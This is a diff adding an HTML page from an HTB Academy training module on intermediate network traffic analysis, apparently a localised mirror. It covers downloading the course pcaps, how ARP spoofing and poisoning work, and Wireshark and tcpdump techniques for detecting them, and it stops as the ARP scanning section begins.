@@ -1,0 +1,1579 @@
+<!doctype html>
+<html lang="id" data-theme="dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark light">
+<title>Intermediate Network Traffic Analysis · HTB Academy Library</title>
+<meta name="description" content="The importance of mastering network traffic analysis in our fast paced, constantly evolving, and intricate network environments cannot be overstated. Confronted with an overwhelming volume of traffic traversing our…">
+<link rel="icon" href="../../assets/img/favicon.svg" type="image/svg+xml">
+<link rel="preload" href="../../assets/fonts/inter.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/space-grotesk.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/main.css">
+<link rel="stylesheet" href="../../assets/css/components.css">
+<link rel="stylesheet" href="../../assets/css/pages.css">
+<link rel="stylesheet" href="../../assets/css/article.css">
+<link rel="stylesheet" href="../../assets/css/responsive.css">
+<script>
+try{var t=localStorage.getItem('htb-portal-theme');if(t==='light'||t==='dark')document.documentElement.dataset.theme=t}catch(e){}
+</script>
+</head>
+<body class="page-module" data-base="../../" data-page="module">
+<a class="skip-link" href="#main">Lewati ke konten</a>
+<div class="app">
+  <aside class="sidebar" id="sidebar" aria-label="Navigasi utama">
+    <div class="sidebar-inner">
+      <a class="brand" href="../../index.html" aria-label="HTB Academy Library, dashboard">
+        <span class="brand-mark"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3 5 6v5c0 4.4 2.9 8.2 7 10 4.1-1.8 7-5.6 7-10V6z"/><path d="m9 12 2 2 4-4"/></svg><span class="brand-prompt">&gt;_</span></span>
+        <span class="brand-text"><strong>HTB Academy</strong><small>Learning Library</small></span>
+      </a>
+      <nav class="nav-main"><a href="../../index.html"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/><rect x="14" y="14" width="7" height="7"/></svg><span>Dashboard</span></a><a href="../../modules/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg><span>Modul</span></a><a href="../../paths/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="6" cy="19" r="2"/><circle cx="18" cy="5" r="2"/><path d="M8 19h5a3 3 0 0 0 3-3V8"/><path d="M6 17V9a4 4 0 0 1 4-4h2"/></svg><span>Learning Path</span></a><a href="../../bookmarks/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg><span>Bookmark</span></a></nav>
+      <div class="side-section">
+        <div class="side-label">Kategori</div>
+        <div class="side-cats"><a class="side-cat" href="../../modules/?category=defensive"><span class="cat-dot cat-defensive"></span>Defensive</a><a class="side-cat" href="../../modules/?category=offensive"><span class="cat-dot cat-offensive"></span>Offensive</a><a class="side-cat" href="../../modules/?category=general"><span class="cat-dot cat-general"></span>General</a><a class="side-cat" href="../../modules/?category=purple"><span class="cat-dot cat-purple"></span>Purple</a></div>
+      </div>
+      <div class="side-section side-paths">
+        <div class="side-label">Learning path</div>
+        <a class="side-link" href="../../paths/">Lihat semua path <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></a>
+      </div>
+      <div class="sidebar-foot">
+        <div class="side-actions">
+          <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+          <span class="local-badge"><span class="dot"></span> Bookmark tersimpan lokal</span>
+        </div>
+      </div>
+    </div>
+  </aside>
+  <div class="app-main">
+    <header class="topbar">
+      <button class="icon-btn menu-btn" type="button" data-menu-toggle aria-label="Buka navigasi" aria-controls="sidebar" aria-expanded="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 7h16"/><path d="M4 12h16"/><path d="M4 17h16"/></svg></button>
+      <div class="topbar-title">Intermediate Network Traffic Analysis</div>
+      <button class="search-trigger" type="button" data-search-open aria-label="Cari modul dan materi">
+        <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><span>Cari modul atau materi…</span><kbd>Ctrl K</kbd>
+      </button>
+      <div class="topbar-right">
+        <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+      </div>
+    </header>
+    <main id="main" class="main">
+<nav class="breadcrumb"><a href="../../index.html">Dashboard</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/">Modul</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/?category=defensive">Defensive</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><span>Intermediate Network Traffic Analysis</span></nav>
+
+<header class="module-hero">
+  <div class="module-hero-main">
+    <div class="module-badges"><a class="badge cat-defensive" href="../../modules/?category=defensive">Defensive</a><a class="badge cat-path" href="../../modules/?path=soc-analyst">SOC Analyst</a><a class="badge cat-path" href="../../modules/?path=crest-cpsa-crt-preparation">CREST CPSA-CRT Preparation</a></div>
+    <h1>Intermediate Network Traffic Analysis</h1>
+    <p class="module-summary">The importance of mastering network traffic analysis in our fast paced, constantly evolving, and intricate network environments cannot be overstated. Confronted with an overwhelming volume of traffic traversing our…</p>
+    <div class="module-meta">
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m12 2 9 5-9 5-9-5z"/><path d="m3 12 9 5 9-5"/><path d="m3 17 9 5 9-5"/></svg>18 bagian</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>±57 menit</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><path d="m21 15-5-5L5 21"/></svg>94 gambar</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg>12.564 kata</span>
+    </div>
+    <div class="module-actions">
+      <button class="btn btn-primary" type="button" data-bookmark="intermediate-network-traffic-analysis" aria-pressed="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> <span>Bookmark</span></button>
+      <a class="btn btn-ghost" href="../../downloads/intermediate-network-traffic-analysis.md" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh .md</a>
+      <button class="btn btn-ghost" type="button" data-print><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 9V3h12v6"/><rect x="4" y="9" width="16" height="8" rx="2"/><path d="M6 17h12v4H6z"/></svg> Cetak</button>
+    </div>
+  </div>
+</header>
+
+<div class="reading-layout">
+  <article class="article" id="article">
+    <section class="lesson" id="section-1" data-section="1"><div class="lesson-kicker">Bagian 01</div><h1>Intermediate Network Traffic Analysis Overview<a class="anchor" href="#section-1" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>The importance of mastering network traffic analysis in our fast-paced, constantly evolving, and intricate network environments cannot be overstated. Confronted with an overwhelming volume of traffic traversing our network infrastructure, it can feel daunting. Our potential to feel ill-equipped or even overwhelmed is an inherent challenge we must overcome.</p>
+<p>In this module, our focus will be on an extensive set of attacks that span crucial components of our network infrastructure. We will delve into attacks that take place on the link layer, the IP layer, and the transport and network layers. Our exploration will even encompass attacks that target the application layer. The goal is to discern patterns and trends within these attacks. Recognizing these patterns equips us with the essential skills to detect and respond to these threats in an efficacious manner.</p>
+<p>Further, we will discuss additional skills to augment our abilities. We will touch upon anomaly detection techniques, delve into facets of log analysis, and investigate some Indicators of Compromise (IOCs). This comprehensive approach not only bolsters our capacity for proactive threat identification but also enhances our reactive measures. Ultimately, this will empower us to identify, report, and respond to threats more effectively and within a shorter time frame.</p>
+<hr>
+<p><strong>Note</strong>: For participating in this module and completing the hands-on exercises, please download <code>pcap_files.zip</code> from the <code>Resources</code> section (upper right corner).</p>
+<p>You can download and uncompress <code>pcaps.zip</code> to a directory named <code>pcaps</code> inside Pwnbox as follows.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">wget -O file.zip 'https://cdn.services-k8s.prod.aws.htb.systems/content/optional_resources/file/4c953c39-abbd-4673-abba-43e137861663.zip' &amp;&amp; mkdir tempdir &amp;&amp; unzip file.zip -d tempdir &amp;&amp; mkdir -p pcaps &amp;&amp; mv tempdir/Intermediate_Network_Traffic_Analysis/* pcaps/ &amp;&amp; rm -r tempdir file.zip
+
+--2026-10-14 01:39:08--  https://cdn.services-k8s.prod.aws.htb.systems/content/optional_resources/file/4c953c39-abbd-4673-abba-43e137861663.zip
+Resolving cdn.services-k8s.prod.aws.htb.systems (cdn.services-k8s.prod.aws.htb.systems)... 109.176.239.0
+Connecting to cdn.services-k8s.prod.aws.htb.systems (cdn.services-k8s.prod.aws.htb.systems)|109.176.239.0|:443... connected.
+HTTP request sent, awaiting response... 200 OK
+Length: 19078200 (18M) [application/zip]
+Saving to: ‘file.zip’
+
+file.zip                                        100%[=====================================================================================================&gt;]  18.19M  --.-KB/s    in 0.08s   
+
+2026-10-14 01:39:08 (242 MB/s) - ‘file.zip’ saved [19078200/19078200]
+
+Archive:  file.zip
+   creating: tempdir/Intermediate_Network_Traffic_Analysis/
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/ARP_Poison.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/ARP_Scan.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/ARP_Spoof.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/basic_fuzzing.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/CRLF_and_host_header_manipulation.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/deauthandbadauth.cap  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/decoy_scanning_nmap.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/dns_enum_detection.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/dns_tunneling.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/funky_dns.pcap  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/funky_icmp.pcap  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/icmp_frag.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/ICMP_rand_source.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/ICMP_rand_source_larg_data.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/ICMP_smurf.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/icmp_tunneling.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/ip_ttl.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/LAND-DoS.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/nmap_ack_scan.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/nmap_fin_scan.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/nmap_frag_fw_bypass.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/nmap_null_scan.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/nmap_syn_scan.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/nmap_xmas_scan.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/number_fuzzing.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/rogueap.cap  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/RST_Attack.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/SSL_renegotiation_edited.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/SSL_renegotiation_original.pcap  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/TCP-hijacking.pcap  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/TCP_rand_source_attacks.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/telnet_tunneling_23.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/telnet_tunneling_9999.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/telnet_tunneling_ipv6.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/udp_tunneling.pcapng  
+  inflating: tempdir/Intermediate_Network_Traffic_Analysis/XSS_Simple.pcapng 
+</code></pre></div></div></section>
+<section class="lesson" id="section-2" data-section="2"><div class="lesson-kicker">Bagian 02</div><h1>ARP Spoofing &amp; Abnormality Detection<a class="anchor" href="#section-2" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>ARP_Spoof.pcapng</code></li>
+</ul>
+<hr>
+<p>The <code>Address Resolution Protocol (ARP)</code> has been a longstanding utility exploited by attackers to launch man-in-the-middle and denial-of-service attacks, among others. Given this prevalence, ARP forms a focal point when we undertake traffic analysis, often being the first protocol we scrutinize. Many ARP-based attacks are broadcasted, not directed specifically at hosts, making them more readily detectable through our packet sniffing techniques.</p>
+<h2 id="section-2-h2-1" class="anchored">How Address Resolution Protocol Works</h2>
+<p>Before identifying ARP anomalies, we need to first comprehend how this protocol functions in its standard, or 'vanilla', operation.</p>
+<p><img class="md-image" src="../../assets/media/d0/d0c2df95a925a621.webp" alt="Diagram of ARP process: Device 192.168.0.1 sends ARP request asking 'Who is 192.168.0.4?' to broadcast address. Device 192.168.0.4 replies with its MAC address to 192.168.0.1. Other devices 192.168.0.3 and 192.168.0.5 are also shown." width="873" height="718" loading="lazy" decoding="async" data-full="../../assets/media/d0/d0c2df95a925a621.webp" data-caption="Diagram of ARP process: Device 192.168.0.1 sends ARP request asking 'Who is 192.168.0.4?' to broadcast address. Device 192.168.0.4 replies with its MAC address to 192.168.0.1. Other devices 192.168.0.3 and 192.168.0.5 are also shown."></p>
+<p>In our network, hosts must know the physical address (MAC address) to which they must send their data. This need gave birth to ARP. Let's elucidate this with a step-by-step process.</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th><strong>Step</strong></th>
+<th><strong>Description</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>1</code></td>
+<td>Imagine our first computer, or Host A, needs to send data to our second computer, Host B. To achieve successful transmission, Host A must ascertain the physical address of Host B.</td>
+</tr>
+<tr>
+<td><code>2</code></td>
+<td>Host A begins by consulting its list of known addresses, the ARP cache, to check if it already possesses this physical address.</td>
+</tr>
+<tr>
+<td><code>3</code></td>
+<td>In the event the address corresponding to the desired IP isn't in the ARP cache, Host A broadcasts an ARP request to all machines in the subnet, inquiring, "Who holds the IP x.x.x.x?"</td>
+</tr>
+<tr>
+<td><code>4</code></td>
+<td>Host B responds to this message with an ARP reply, "Hello, Host A, my IP is x.x.x.x and is mapped to MAC address aa:aa:aa:aa:aa:aa."</td>
+</tr>
+<tr>
+<td><code>5</code></td>
+<td>On receiving this response, Host A updates its ARP cache with the new IP-to-MAC mapping.</td>
+</tr>
+<tr>
+<td><code>6</code></td>
+<td>Occasionally, a host might install a new interface, or the IP address previously allocated to the host might expire, necessitating an update and remapping of the ARP cache. Such instances could introduce complications when we analyze our network traffic.</td>
+</tr>
+</tbody>
+</table></div><hr>
+<h2 id="section-2-h2-2" class="anchored">ARP Poisoning &amp; Spoofing</h2>
+<p>In an ideal scenario, robust controls would be in place to thwart these attacks, but in reality, this isn't always feasible. To comprehend our Indicators of Compromise (IOCs) more effectively, let's delve into the behavior of ARP Poisoning and Spoofing attacks.</p>
+<p><img class="md-image" src="../../assets/media/89/89ef027b8b13e9b8.webp" alt="Diagram showing ARP communication: Device 192.168.0.5 with MAC bb:bb:bb:bb:bb:bb connects to 192.168.0.1. Device 192.168.0.8 with MAC cc:cc:cc:cc:cc:cc connects to 192.168.0.1 with MAC aa:aa:aa:aa:aa:aa." width="860" height="668" loading="lazy" decoding="async" data-full="../../assets/media/89/89ef027b8b13e9b8.webp" data-caption="Diagram showing ARP communication: Device 192.168.0.5 with MAC bb:bb:bb:bb:bb:bb connects to 192.168.0.1. Device 192.168.0.8 with MAC cc:cc:cc:cc:cc:cc connects to 192.168.0.1 with MAC aa:aa:aa:aa:aa:aa."></p>
+<p>Detecting these attacks can be challenging, as they mimic the communication structure of standard ARP traffic. Yet, certain ARP requests and replies can reveal their nefarious nature. Let's illustrate how these attacks function, enabling us to better identify them during our traffic analysis.</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th><strong>Step</strong></th>
+<th><strong>Description</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>1</code></td>
+<td>Consider a network with three machines: the victim's computer, the router, and the attacker's machine.</td>
+</tr>
+<tr>
+<td><code>2</code></td>
+<td>The attacker initiates their ARP cache poisoning scheme by dispatching counterfeit ARP messages to both the victim's computer and the router.</td>
+</tr>
+<tr>
+<td><code>3</code></td>
+<td>The message to the victim's computer asserts that the gateway's (router's) IP address corresponds to the physical address of the attacker's machine.</td>
+</tr>
+<tr>
+<td><code>4</code></td>
+<td>Conversely, the message to the router claims that the IP address of the victim's machine maps to the physical address of the attacker's machine.</td>
+</tr>
+<tr>
+<td><code>5</code></td>
+<td>On successfully executing these requests, the attacker may manage to corrupt the ARP cache on both the victim's machine and the router, causing all data to be misdirected to the attacker's machine.</td>
+</tr>
+<tr>
+<td><code>6</code></td>
+<td>If the attacker configures traffic forwarding, they can escalate the situation from a denial-of-service to a man-in-the-middle attack.</td>
+</tr>
+<tr>
+<td><code>7</code></td>
+<td>By examining other layers of our network model, we might discover additional attacks. The attacker could conduct DNS spoofing to redirect web requests to a bogus site or perform SSL stripping to attempt the interception of sensitive data in transit.</td>
+</tr>
+</tbody>
+</table></div><p>Detecting these attacks is one aspect, but averting them is a whole different challenge. We could potentially fend off these attacks with controls such as:</p>
+<ol>
+<li>
+<p><code>Static ARP Entries</code>: By disallowing easy rewrites and poisoning of the ARP cache, we can stymie these attacks. This, however, necessitates increased maintenance and oversight in our network environment.</p>
+</li>
+<li>
+<p><code>Switch and Router Port Security</code>: Implementing network profile controls and other measures can ensure that only authorized devices can connect to specific ports on our network devices, effectively blocking machines attempting ARP spoofing/poisoning.</p>
+</li>
+</ol>
+<hr>
+<h2 id="section-2-h2-3" class="anchored">Installing &amp; Starting TCPDump</h2>
+<p>To effectively capture this traffic, especially in the absence of configured network monitoring software, we can employ tools like <code>tcpdump</code> and <code>Wireshark</code>, or simply <code>Wireshark</code> for Windows hosts.</p>
+<p>We can typically find <code>tcpdump</code> located in <code>/usr/sbin/tcpdump</code>. However, if the tool isn't installed, it can be installed using the appropriate command, which will be provided based on the specific system requirements.</p>
+<h4>TCPDump</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo apt install tcpdump -y
+</code></pre></div><p>To initiate the traffic capture, we can employ the command-line tool <code>tcpdump</code>, specifying our network interface with the <code>-i</code> switch, and dictating the name of the output capture file using the <code>-w</code> switch.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo tcpdump -i eth0 -w filename.pcapng
+</code></pre></div><h2 id="section-2-h2-4" class="anchored">Finding ARP Spoofing</h2>
+<p>For detecting ARP Spoofing attacks, we'll need to open the related traffic capture file (<code>ARP_Spoof.pcapng</code>) from this module's resources using Wireshark.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">wireshark ARP_Spoof.pcapng
+</code></pre></div><p>Once we've navigated to Wireshark, we can streamline our view to focus solely on ARP requests and replies by employing the filter <code>arp.opcode</code>.</p>
+<p><img class="md-image" src="../../assets/media/7d/7ddb22d30817ed9e.webp" alt="Wireshark capture showing ARP requests and replies. Source: PcsCompu_53:0c:ba, Destination: Broadcast and Netgear_e2:d5:c3. Protocol: ARP. Info includes 'Who has 192.168.10.4?' and '192.168.10.4 is at 08:00:27:53:0c:ba'." width="1141" height="467" loading="lazy" decoding="async" data-full="../../assets/media/7d/7ddb22d30817ed9e.webp" data-caption="Wireshark capture showing ARP requests and replies. Source: PcsCompu_53:0c:ba, Destination: Broadcast and Netgear_e2:d5:c3. Protocol: ARP. Info includes 'Who has 192.168.10.4?' and '192.168.10.4 is at 08:00:27:53:0c:ba'."></p>
+<p>A key red flag we need to monitor is any anomaly in traffic emanating from a specific host. For instance, one host incessantly broadcasting ARP requests and replies to another host could be a telltale sign of ARP spoofing.</p>
+<p>In such a scenario, we might identify that the MAC address <code>08:00:27:53:0C:BA is behaving suspiciously</code>.</p>
+<p>To ascertain this, we can fine-tune our analysis to inspect solely the interactions—both requests and replies—among the attacker's machine, the victim's machine, and the router. The opcode functionality in <code>Wireshark</code> can simplify this process.</p>
+<ol>
+<li><code>Opcode == 1</code>: This represents all types of ARP Requests</li>
+<li><code>Opcode == 2</code>: This signifies all types of ARP Replies</li>
+</ol>
+<p>As a preliminary step, we could scrutinize the requests dispatched using the following filter.</p>
+<ul>
+<li><code>arp.opcode == 1</code></li>
+</ul>
+<p><img class="md-image" src="../../assets/media/4c/4ccc6ab9ac3f91e8.webp" alt="Wireshark capture showing ARP requests. Source: PcsCompu_53:0c:ba and ASUSTeK_ec:0e:7f, both to Broadcast. Protocol: ARP. Info includes 'Who has 192.168.10.4?' and 'Who has 192.168.10.1? (duplicate use detected)'." width="1229" height="180" loading="lazy" decoding="async" data-full="../../assets/media/4c/4ccc6ab9ac3f91e8.webp" data-caption="Wireshark capture showing ARP requests. Source: PcsCompu_53:0c:ba and ASUSTeK_ec:0e:7f, both to Broadcast. Protocol: ARP. Info includes 'Who has 192.168.10.4?' and 'Who has 192.168.10.1? (duplicate use detected)'."></p>
+<p>Almost instantly, we should notice a red flag - an address duplication, accompanied by a warning message. If we delve into the details of the error message within Wireshark, we should be able to extract additional information.</p>
+<p><img class="md-image" src="../../assets/media/7a/7a111d41d4c9dce9.webp" alt="Wireshark capture showing ARP request with duplicate IP address detection for 192.168.10.4. Source: ASUSTeK_ec:0e:7f, Destination: Broadcast. Duplicate use detected by 08:00:27:53:0c:ba." width="1046" height="182" loading="lazy" decoding="async" data-full="../../assets/media/7a/7a111d41d4c9dce9.webp" data-caption="Wireshark capture showing ARP request with duplicate IP address detection for 192.168.10.4. Source: ASUSTeK_ec:0e:7f, Destination: Broadcast. Duplicate use detected by 08:00:27:53:0c:ba."></p>
+<p>Upon immediate inspection, we might discern that one IP address is mapped to two different MAC addresses. We can validate this on a Linux system by executing the appropriate commands.</p>
+<h4>ARP</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">arp -a | grep 50:eb:f6:ec:0e:7f
+
+? (192.168.10.4) at 50:eb:f6:ec:0e:7f [ether] on eth0
+</code></pre></div><div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">arp -a | grep 08:00:27:53:0c:ba
+
+? (192.168.10.4) at 08:00:27:53:0c:ba [ether] on eth0
+</code></pre></div><p>In this situation, we might identify that our ARP cache, in fact, contains both MAC addresses allocated to the same IP address - an anomaly that warrants our immediate attention.</p>
+<p>To sift through more duplicate records, we can utilize the subsequent Wireshark filter.</p>
+<ul>
+<li><code>arp.duplicate-address-detected &amp;&amp; arp.opcode == 2</code></li>
+</ul>
+<hr>
+<h2 id="section-2-h2-5" class="anchored">Identifying The Original IP Addresses</h2>
+<p>A crucial question we need to pose is, what were the initial IP addresses of these devices? Understanding this aids us in determining which device altered its IP address through MAC spoofing. After all, if this attack was exclusively performed via ARP, the victim machine's IP address should remain consistent. Conversely, the attacker's machine might possess a different historical IP address.</p>
+<p>We can unearth this information within an ARP request and expedite the discovery process using this Wireshark filter.</p>
+<ul>
+<li><code>(arp.opcode) &amp;&amp; ((eth.src == 08:00:27:53:0c:ba) || (eth.dst == 08:00:27:53:0c:ba))</code></li>
+</ul>
+<p><img class="md-image" src="../../assets/media/49/499402c062754d82.webp" alt="Wireshark capture showing ARP request details. Source: PcsCompu_53:0c:ba, Destination: Broadcast. Sender IP: 192.168.10.5, Target IP: 192.168.10.4." width="1038" height="226" loading="lazy" decoding="async" data-full="../../assets/media/49/499402c062754d82.webp" data-caption="Wireshark capture showing ARP request details. Source: PcsCompu_53:0c:ba, Destination: Broadcast. Sender IP: 192.168.10.5, Target IP: 192.168.10.4."></p>
+<p>In this case, we might instantly note that the MAC address <code>08:00:27:53:0c:ba</code> was initially linked to the IP address <code>192.168.10.5</code>, but this was recently switched to <code>192.168.10.4</code>. This transition is indicative of a deliberate attempt at ARP spoofing or cache poisoning.</p>
+<p>Additionally, examining the traffic from these MAC addresses with the following Wireshark filter can prove insightful:</p>
+<ul>
+<li><code>eth.addr == 50:eb:f6:ec:0e:7f or eth.addr ==  08:00:27:53:0c:ba</code></li>
+</ul>
+<p><img class="md-image" src="../../assets/media/51/51744ffc9de5acce.webp" alt="Wireshark capture showing TCP and ARP packets. TCP packets involve IPs 204.79.197.254 and 192.168.10.4 with various flags. ARP requests from PcsCompu_53:0c:ba and ASUSTeK_ec:0e:7f to Broadcast, detecting duplicate IP use." width="1246" height="142" loading="lazy" decoding="async" data-full="../../assets/media/51/51744ffc9de5acce.webp" data-caption="Wireshark capture showing TCP and ARP packets. TCP packets involve IPs 204.79.197.254 and 192.168.10.4 with various flags. ARP requests from PcsCompu_53:0c:ba and ASUSTeK_ec:0e:7f to Broadcast, detecting duplicate IP use."></p>
+<p>Right off the bat, we might notice some inconsistencies with TCP connections. If TCP connections are consistently dropping, it's an indication that the attacker is not forwarding traffic between the victim and the router.</p>
+<p>If the attacker is, in fact, forwarding the traffic and is operating as a man-in-the-middle, we might observe identical or nearly symmetrical transmissions from the victim to the attacker and from the attacker to the router.</p>
+</div></section>
+<section class="lesson" id="section-3" data-section="3"><div class="lesson-kicker">Bagian 03</div><h1>ARP Scanning &amp; Denial-of-Service<a class="anchor" href="#section-3" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>We might discern additional aberrant behaviors within the ARP requests and replies. It is common knowledge that poisoning and spoofing form the core of most ARP-based <code>denial-of-service (DoS)</code> and <code>man-in-the-middle (MITM)</code> attacks. However, adversaries could also exploit ARP for information gathering. Thankfully, we possess the skills to detect and evaluate these tactics following similar procedures.</p>
+<h2 id="section-3-h2-1" class="anchored">ARP Scanning Signs</h2>
+<p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>ARP_Scan.pcapng</code></li>
+</ul>
+<p>Some typical red flags indicative of ARP scanning are:</p>
+<ol>
+<li>
+<p><code>Broadcast ARP requests sent to sequential IP addresses (.1,.2,.3,...)</code></p>
+</li>
+<li>
+<p><code>Broadcast ARP requests sent to non-existent hosts</code></p>
+</li>
+<li>
+<p><code>Potentially, an unusual volume of ARP traffic originating from a malicious or compromised host</code></p>
+</li>
+</ol>
+<h2 id="section-3-h2-2" class="anchored">Finding ARP Scanning</h2>
+<p>Without delay, if we were to open the related traffic capture file (<code>ARP_Scan.pcapng</code>) in Wireshark and apply the filter <code>arp.opcode</code>, we might observe the following:</p>
